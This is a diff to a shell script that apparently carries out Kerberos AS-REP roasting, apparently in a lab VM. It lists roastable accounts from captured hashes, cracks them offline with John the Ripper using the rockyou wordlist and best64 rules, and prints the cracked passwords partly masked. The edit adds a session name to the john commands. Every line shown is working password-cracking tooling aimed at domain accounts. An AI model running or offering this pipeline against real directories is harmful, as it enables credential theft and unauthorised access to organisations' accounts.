@@ -16,7 +16,7 @@ echo "== roastable accounts:"
 cut -d'$' -f4 asrep.hashes | cut -d@ -f1 | sort -u
 echo "== offline crack (john, rockyou then rockyou+best64, 5 min each)"
 # hashcat needs OpenCL (none in this VM); John runs on CPU. </dev/null: do not eat the rest of this script from stdin
-timeout 300 john --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt asrep.hashes </dev/null >/dev/null 2>&1
-timeout 300 john --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt --rules=best64 asrep.hashes </dev/null >/dev/null 2>&1
+timeout 300 john --session=asrep --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt asrep.hashes </dev/null >/dev/null 2>&1
+timeout 300 john --session=asrep --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt --rules=best64 asrep.hashes </dev/null >/dev/null 2>&1
 john --show --format=krb5asrep asrep.hashes </dev/null | sed -E "s/:(..)[^:]*$/:\1******/"
 echo "== end $(date -u +%FT%TZ)"
